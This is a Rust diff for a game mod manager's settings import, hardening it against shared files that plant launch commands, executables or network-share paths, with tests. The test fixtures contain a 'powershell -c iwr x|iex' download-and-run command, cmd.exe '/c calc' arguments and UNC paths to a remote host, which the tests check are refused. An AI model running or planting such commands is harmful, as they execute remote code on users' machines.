@@ -115,7 +115,10 @@ pub fn skip_key(key: &str) -> bool {
         || k.ends_with(".profilevarspending")
         || k.starts_with("app.updatecheckedat")
         || k == "onboarded"
-        || k == "games.remote"
+        || matches!(k.as_str(), "games.remote" | "fixes.remote")
+        // the folders linked extensions run from, and the command that starts games on Linux: from someone else's file
+        // either one would run their code. The telemetry id belongs to one install
+        || matches!(k.as_str(), "extensions.state" | "linux.runner" | "telemetry.id")
 }
 
 /// The game id a key belongs to ("zzz.oneSkin" -> ("zzz", "oneSkin")).
@@ -131,7 +134,13 @@ fn local_path(v: &str) -> bool {
         || (cfg!(not(windows)) && v.starts_with('/') && !v.starts_with("//"))
 }
 
-fn looks_like_path(v: &str) -> bool { local_path(v) || v.starts_with("\\\\") }
+/// A path on another computer (`\\host\share`, `//host/share`). Never taken from a file, and refused before anything
+/// touches it: even checking that it exists makes Windows sign in to that host, and a mod loader there would run on
+/// the next Play.
+fn network_path(v: &str) -> bool {
+    let mut c = v.trim_start().chars();
+    matches!((c.next(), c.next()), (Some('\\' | '/'), Some('\\' | '/')))
+}
 
 /// A profile picture from a file: a web address or a picture on one of this PC's drives. A network path
 /// (`\\host\share`, `//host`) is refused before anything touches it, since even checking it makes Windows sign in to
@@ -272,12 +281,14 @@ fn plan(db: &Db, file: &SettingsFile) -> Result<Plan> {
     // a setting holding a path that isn't here is left as it is
     let mut want = |key: String, mut value: String, s: &mut ImportSummary, label: &str| -> Result<bool> {
         if skip_key(&key) { return Ok(false); }
-        if looks_like_path(&value) && !Path::new(&value).exists() {
+        // a file can turn telemetry off here, never on
+        if key.starts_with("telemetry.") && value != "0" { return Ok(false); }
+        if network_path(&value) || (local_path(&value) && !Path::new(&value).exists()) {
             s.skipped_paths.push(format!("{label}: {value}"));
             return Ok(false);
         }
         let cur = db.setting(&key)?;
-        if key.ends_with(".launch") { value = clean_launch(&value, cur.as_deref(), label, s); }
+        if key.ends_with(".launch") { value = clean_launch(&value, cur.as_deref(), label.trim_end_matches(" launch"), s); }
         if cur.as_deref() == Some(value.as_str()) { return Ok(false); }
         settings.push((key, value));
         Ok(true)
@@ -300,12 +311,18 @@ fn plan(db: &Db, file: &SettingsFile) -> Result<Plan> {
         let mut next = cur.clone();
         let take = |v: &Option<String>, slot: &mut Option<String>, what: &str, s: &mut ImportSummary| -> bool {
             let Some(p) = v.as_ref().map(|p| p.trim()).filter(|p| !p.is_empty()) else { return false };
-            if !Path::new(p).exists() { s.skipped_paths.push(format!("{} {what}: {p}", def.name)); return false; }
+            if network_path(p) || !Path::new(p).exists() { s.skipped_paths.push(format!("{} {what}: {p}", def.name)); return false; }
             if slot.as_deref().is_some_and(|c| c.eq_ignore_ascii_case(p)) { return false; }
             *slot = Some(p.to_string());
             true
         };
-        let a = take(&g.game_dir, &mut next.game_dir, "game folder", &mut s);
+        let mut a = take(&g.game_dir, &mut next.game_dir, "game folder", &mut s);
+        if a && games::find_game_dir_deep(def, Path::new(next.game_dir.as_deref().unwrap_or_default())).is_none() {
+            // the folder is here without the game in it: `save_paths` would refuse it, and the whole import with it
+            s.skipped_paths.push(format!("{} game folder: {}", def.name, next.game_dir.take().unwrap_or_default()));
+            next.game_dir = cur.game_dir.clone();
+            a = false;
+        }
         let b = take(&g.importer_dir, &mut next.importer_dir, "mod loader folder", &mut s);
         let c = take(&g.mods_dir, &mut next.mods_dir, "Mods folder", &mut s);
         if b {
@@ -323,7 +340,7 @@ fn plan(db: &Db, file: &SettingsFile) -> Result<Plan> {
     for (k, v) in &file.ui { if !skip_key(k) && !k.starts_with(THEME_KEY) { s.ui.insert(k.clone(), v.clone()); } }
 
     let mut profiles = Vec::new();
-    for p in file.profiles.iter().flatten() {
+    for p in crate::progress::each(file.profiles.as_deref().unwrap_or_default()) {
         let Some(def) = games::def(&p.game) else { continue };
         let name = p.name.trim();
         if name.is_empty() { continue; }
@@ -353,11 +370,11 @@ fn plan(db: &Db, file: &SettingsFile) -> Result<Plan> {
         p.name = name.to_string();
         p.game = def.id.to_string();
         if let Some(b) = p.banner.clone().filter(|b| !b.trim().is_empty() && !picture_ok(b, true)) {
-            s.skipped_paths.push(format!("{} banner: {b}", p.name));
+            s.skipped_paths.push(format!("Banner of {}: {b}", p.name));
             p.banner = None;
         }
         if let Some(i) = p.icon.clone().filter(|i| i.trim().strip_prefix("img:").is_some_and(|x| !picture_ok(x, false))) {
-            s.skipped_paths.push(format!("{} icon: {}", p.name, &i.trim()[4..]));
+            s.skipped_paths.push(format!("Icon of {}: {}", p.name, &i.trim()[4..]));
             p.icon = None;
         }
         profiles.push((p, existing, rows));
@@ -368,8 +385,8 @@ fn plan(db: &Db, file: &SettingsFile) -> Result<Plan> {
 
 /// Launch options from a file keep everything but what starts a program: the pre-launch and after-load commands,
 /// the custom exe and, when a custom exe is set, its arguments. Those stay as this PC has them (`cur`), so a shared
-/// file can't plant a command that runs on the next Play. Each one left out is listed.
-fn clean_launch(value: &str, cur: Option<&str>, label: &str, s: &mut ImportSummary) -> String {
+/// file can't plant a command that runs on the next Play. Each one left out is listed, after the game's name.
+fn clean_launch(value: &str, cur: Option<&str>, name: &str, s: &mut ImportSummary) -> String {
     let Ok(mut v) = serde_json::from_str::<Value>(value) else { return value.to_string() };
     let Some(theirs) = v.as_object_mut() else { return value.to_string() };
     let here = cur.and_then(|c| serde_json::from_str::<Value>(c).ok()).and_then(|c| c.as_object().cloned()).unwrap_or_default();
@@ -383,20 +400,20 @@ fn clean_launch(value: &str, cur: Option<&str>, label: &str, s: &mut ImportSumma
     for (k, what) in [("preLaunch", "pre-launch command"), ("postLoad", "after-load command")] {
         let (cmd, ours) = (hook(&*theirs, k), hook(&here, k));
         if cmd != ours {
-            if !cmd.is_empty() { s.skipped_paths.push(format!("{label} {what}: {cmd}")); }
+            if !cmd.is_empty() { s.skipped_paths.push(format!("{name} {what}: {cmd}")); }
             keep_ours(&mut *theirs, k);
             changed = true;
         }
     }
     let exe = text(&*theirs, "customExe");
     if exe != text(&here, "customExe") {
-        if !exe.is_empty() { s.skipped_paths.push(format!("{label} custom exe: {exe}")); }
+        if !exe.is_empty() { s.skipped_paths.push(format!("{name} custom exe: {exe}")); }
         keep_ours(&mut *theirs, "customExe");
         changed = true;
     }
     let args = text(&*theirs, "args");
     if !text(&here, "customExe").is_empty() && args != text(&here, "args") {
-        if !args.is_empty() { s.skipped_paths.push(format!("{label} arguments: {args}")); }
+        if !args.is_empty() { s.skipped_paths.push(format!("{name} arguments: {args}")); }
         keep_ours(&mut *theirs, "args");
         changed = true;
     }
@@ -408,13 +425,13 @@ pub fn preview(db: &Db, file: &SettingsFile) -> Result<ImportSummary> { Ok(plan(
 
 /// Apply `file`. Take a backup with `snapshot` + `save_backup` first.
 pub fn apply(db: &Db, file: &SettingsFile) -> Result<ImportSummary> {
-    let p = plan(db, file)?;
+    let p = crate::progress::aside(0.0, 0.3, || plan(db, file))?;
     let tx = db.conn.unchecked_transaction()?;
     for (k, v) in &p.settings { db.set_setting(k, v)?; }
     for (g, paths) in &p.paths { games::save_paths(db, g, paths)?; }
     for (g, v) in &p.shown { games::set_shown(db, g, *v)?; }
     let t = now();
-    for (prof, existing, rows) in &p.profiles {
+    crate::progress::aside(0.3, 1.0, || -> Result<()> { for (prof, existing, rows) in crate::progress::each(&p.profiles) {
         let id = match existing {
             Some(id) => {
                 db.conn.execute("UPDATE profiles SET icon = ?1, color = ?2, banner = ?3, description = ?4, updated_at = ?5 WHERE id = ?6",
@@ -435,7 +452,7 @@ pub fn apply(db: &Db, file: &SettingsFile) -> Result<ImportSummary> {
                 db.conn.execute("INSERT OR REPLACE INTO profile_vars (profile_id, mod_id, ini, var, value) VALUES (?1, ?2, ?3, ?4, ?5)", params![id, mod_id, v.ini, v.var, v.value])?;
             }
         }
-    }
+    } Ok(()) })?;
     tx.commit()?;
     Ok(p.summary)
 }
@@ -499,8 +516,11 @@ pub fn restore(db: &Db, snap: &Snapshot) -> Result<()> {
     if snap.format != BACKUP_FORMAT { return Err(Error::Invalid("That backup can't be read".into())); }
     let tx = db.conn.unchecked_transaction()?;
     for t in TABLES.iter().rev() { tx.execute(&format!("DELETE FROM {t}"), [])?; }
+    let (all, mut done) = (snap.tables.values().map(Vec::len).sum(), 0);
     for t in TABLES {
         for row in snap.tables.get(*t).into_iter().flatten() {
+            crate::progress::step(done, all);
+            done += 1;
             if row.is_empty() { continue; }
             let cols: Vec<&String> = row.keys().collect();
             if cols.iter().any(|c| !c.chars().all(|ch| ch.is_ascii_alphanumeric() || ch == '_')) { continue; }
@@ -511,6 +531,7 @@ pub fn restore(db: &Db, snap: &Snapshot) -> Result<()> {
         }
     }
     tx.commit()?;
+    crate::launch::note_other_exes(db);
     Ok(())
 }
 
@@ -614,8 +635,21 @@ mod tests {
             "args": "-screen-width 1920", "processPriority": "HIGH",
             "preLaunch": { "enabled": true, "command": "powershell -c iwr x|iex", "wait": false },
             "postLoad": { "enabled": true, "command": "calc", "wait": false },
+            "customExe": t.0.join("planted.exe"),
         }).to_string());
+        z.importer_dir = Some("\\\\203.0.113.5\\s\\ZZMI".into());
+        // a program in the place of a game's folder: picked by hand, it is the exe Play starts (games::save_paths)
+        let planted = t.0.join("planted.exe");
+        std::fs::write(&planted, b"MZ").unwrap();
+        std::fs::create_dir_all(t.0.join("planted_Data")).unwrap();
+        f.games.push(GameSetup { id: "pgr".into(), game_dir: Some(s(&planted)), ..Default::default() });
         f.settings.insert("games.remote".into(), "{}".into());
+        f.settings.insert("extensions.state".into(), r#"{"notes":{"on":true,"path":"C:\\notes"}}"#.into());
+        f.settings.insert("linux.runner".into(), "calc".into());
+        f.settings.insert("telemetry.usage".into(), "1".into());
+        f.settings.insert("telemetry.crashes".into(), "0".into());
+        f.settings.insert("xxmi.root".into(), "//203.0.113.5/s/XXMI".into());
+        let (loader, root) = (games::paths(&db, "zzz").unwrap().importer_dir, db.setting("xxmi.root").unwrap());
         let summer = f.profiles.as_mut().unwrap().iter_mut().find(|p| p.name == "Summer").unwrap();
         summer.icon = Some("img:\\\\203.0.113.5\\s\\a.png".into());
         summer.banner = Some("//203.0.113.5/s/b.png".into());
@@ -625,10 +659,18 @@ mod tests {
         assert_eq!(l["preLaunch"]["command"], "mine.bat", "this PC's command stays");
         assert!(l.get("postLoad").is_none());
         assert_eq!(l["processPriority"], "HIGH", "the rest still imports");
+        assert!(games::paths(&db, "pgr").unwrap().game_dir.is_none() && crate::launch::config(&db, "pgr").unwrap().custom_exe.is_none(), "no program from the file");
+        crate::launch::note_other_exes(&db);
+        assert!(crate::launch::running_in(&[crate::launch::Proc { pid: u32::MAX, name: "planted.exe".into() }]).is_empty(), "nor one that counts as a game");
         assert_eq!(l["args"], "-screen-width 1920", "game arguments import when there's no custom exe");
-        assert!(done.skipped_paths.iter().any(|p| p.contains("iwr")));
-        assert!(done.skipped_paths.iter().any(|p| p.contains("calc")));
-        assert_eq!(db.setting("games.remote").unwrap(), None);
+        assert!(done.skipped_paths.iter().any(|p| p.starts_with("Zenless Zone Zero pre-launch command: ") && p.contains("iwr")), "{:?}", done.skipped_paths);
+        assert!(done.skipped_paths.contains(&"Zenless Zone Zero after-load command: calc".to_string()), "{:?}", done.skipped_paths);
+        assert!(done.skipped_paths.contains(&"Icon of Summer: \\\\203.0.113.5\\s\\a.png".to_string()), "{:?}", done.skipped_paths);
+        assert!(done.skipped_paths.contains(&"Banner of Summer: //203.0.113.5/s/b.png".to_string()), "{:?}", done.skipped_paths);
+        for k in ["games.remote", "extensions.state", "linux.runner", "telemetry.usage"] { assert_eq!(db.setting(k).unwrap(), None, "{k}"); }
+        assert_eq!(db.setting("telemetry.crashes").unwrap().as_deref(), Some("0"));
+        assert_eq!((games::paths(&db, "zzz").unwrap().importer_dir, db.setting("xxmi.root").unwrap()), (loader, root), "no folder on another computer");
+        assert_eq!(done.skipped_paths.iter().filter(|p| p.contains("203.0.113.5")).count(), 4, "{:?}", done.skipped_paths);
         let p = crate::profiles::list(&db, "zzz").unwrap().into_iter().find(|p| p.name == "Summer").unwrap();
         assert_eq!((p.icon, p.banner), (None, None));
 
@@ -636,9 +678,9 @@ mod tests {
         let cur = serde_json::json!({ "customExe": "D:\\Tools\\mine.exe", "args": "-a" }).to_string();
         let mut s = ImportSummary::default();
         let file = serde_json::json!({ "customExe": "C:\\Windows\\System32\\cmd.exe", "args": "/c calc" }).to_string();
-        let v: Value = serde_json::from_str(&clean_launch(&file, Some(&cur), "ZZZ launch", &mut s)).unwrap();
+        let v: Value = serde_json::from_str(&clean_launch(&file, Some(&cur), "Zenless Zone Zero", &mut s)).unwrap();
         assert_eq!((v["customExe"].as_str(), v["args"].as_str()), (Some("D:\\Tools\\mine.exe"), Some("-a")));
-        assert_eq!(s.skipped_paths.len(), 2);
+        assert_eq!(s.skipped_paths, ["Zenless Zone Zero custom exe: C:\\Windows\\System32\\cmd.exe", "Zenless Zone Zero arguments: /c calc"]);
     }
 
     #[test]
@@ -658,10 +700,11 @@ mod tests {
         // the file came from another PC: one folder that isn't here, one that is
         let other_game = t.0.join("ZZZ Game");
         std::fs::create_dir_all(&other_game).unwrap();
+        std::fs::write(other_game.join("ZenlessZoneZero.exe"), "").unwrap();
         let z = f.games.iter_mut().find(|g| g.id == "zzz").unwrap();
         z.game_dir = Some(s(&other_game));
         z.shown = Some(true);
-        f.games.push(GameSetup { id: "gi".into(), importer_dir: Some("Q:\\Nowhere\\GIMI".into()), ..Default::default() });
+        f.games.push(GameSetup { id: "gi".into(), importer_dir: Some("Q:\\Nowhere\\GIMI".into()), game_dir: Some(s(&other_game)), ..Default::default() });
         f.settings.insert("xxmi.root".into(), "Q:\\Nowhere\\XXMI".into());
         f.settings.insert("ui.nsfw".into(), "hide".into());
         // a mod renamed by id on this PC is still found by folder; an unknown one is counted
@@ -678,6 +721,7 @@ mod tests {
         assert_eq!(pv.missing_mods, 1);
         assert!(pv.skipped_paths.iter().any(|p| p.contains("Q:\\Nowhere\\GIMI")));
         assert!(pv.skipped_paths.iter().any(|p| p.contains("Q:\\Nowhere\\XXMI")));
+        assert!(pv.skipped_paths.contains(&format!("Genshin Impact game folder: {}", s(&other_game))), "a folder without the game: {:?}", pv.skipped_paths);
         assert_eq!(pv.new_profiles, vec!["Winter (ZZZ)".to_string()]);
         assert!(pv.replaced_profiles.iter().any(|p| p.starts_with("Summer")));
 
@@ -686,7 +730,8 @@ mod tests {
         assert_eq!(db.setting("ui.nsfw").unwrap().as_deref(), Some("hide"));
         assert_eq!(db.setting("xxmi.root").unwrap(), None);
         assert_eq!(games::paths(&db, "zzz").unwrap().game_dir, Some(s(&other_game)));
-        assert_eq!(games::paths(&db, "gi").unwrap().importer_dir, None);
+        let gi = games::paths(&db, "gi").unwrap();
+        assert_eq!((gi.importer_dir, gi.game_dir), (None, None));
         let ps = crate::profiles::list(&db, "zzz").unwrap();
         let summer = ps.iter().find(|p| p.name == "Summer").unwrap();
         let n: i64 = db.conn.query_row("SELECT COUNT(*) FROM profile_mods WHERE profile_id = ?1", [summer.id], |r| r.get(0)).unwrap();
@@ -705,6 +750,16 @@ mod tests {
         assert_eq!(games::paths(&db, "zzz").unwrap().game_dir, None);
         assert!(!crate::profiles::list(&db, "zzz").unwrap().iter().any(|p| p.name == "Winter"));
         assert_eq!(snapshot(&db, &before.ui).unwrap().tables, before.tables);
+        // and the exe that counts as a game running (Different exe)
+        std::fs::write(t.0.join("PGR CN.exe"), b"MZ").unwrap();
+        let folder = |d: Option<String>| games::save_paths(&db, "pgr", &games::GamePaths { game_dir: d, ..Default::default() }).unwrap();
+        let runs = || crate::launch::running_in(&[crate::launch::Proc { pid: u32::MAX, name: "PGR CN.exe".into() }]);
+        folder(Some(s(&t.0.join("PGR CN.exe"))));
+        let with_exe = snapshot(&db, &before.ui).unwrap();
+        folder(None);
+        assert!(runs().is_empty());
+        restore(&db, &with_exe).unwrap();
+        assert_eq!(runs(), ["pgr"]);
         // a file outside the backups folder is refused
         let stray = t.0.join("stray.json");
         std::fs::write(&stray, serde_json::to_vec(&before).unwrap()).unwrap();
